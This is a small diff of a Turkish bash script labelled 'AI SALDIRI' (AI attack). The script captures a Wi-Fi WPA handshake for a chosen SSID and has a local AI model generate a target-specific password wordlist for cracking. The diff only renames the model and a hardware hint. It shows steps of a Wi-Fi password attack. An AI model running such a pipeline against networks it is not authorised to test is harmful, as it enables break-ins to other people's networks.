@@ -11,9 +11,9 @@ grab(){ grep -oE "BULUNDU: '[^']+'" | sed "s/.*'\(.*\)'/\1/" | head -1; }
 echo "════════ AI SALDIRI // $SSID ════════"
 echo ">> [1/4] Handshake yakalaniyor (cift bant). Kendi aginsa hedef cihazi KAPAT-AC."
 bash "$DIR/mac_handshake.sh" "$SSID" "$SECS" 2>&1 | grep -vE '^\s*$' | tail -8
-[ -s /tmp/hs_last.pcap ] || { echo ">> [X] Handshake yok (dahili kart deauth atamaz; cihaz baglanmali / Kali+adaptor)."; exit 2; }
+[ -s /tmp/hs_last.pcap ] || { echo ">> [X] Handshake yok (dahili kart deauth atamaz; cihaz baglanmali / Linux kutusu+adaptor)."; exit 2; }
 
-echo ">> [2/4] AI hedefe-ozel wordlist uretiliyor (qwen3-hacker)..."
+echo ">> [2/4] AI hedefe-ozel wordlist uretiliyor (ogg-qwen)..."
 AIW=$("$PY" "$DIR/aiwordlist.py" "$HINTS" 300 2>/dev/null | grep -oE '/[^ ]+\.txt' | head -1)
 echo "   AI wordlist: ${AIW:-<uretilemedi>}"
 
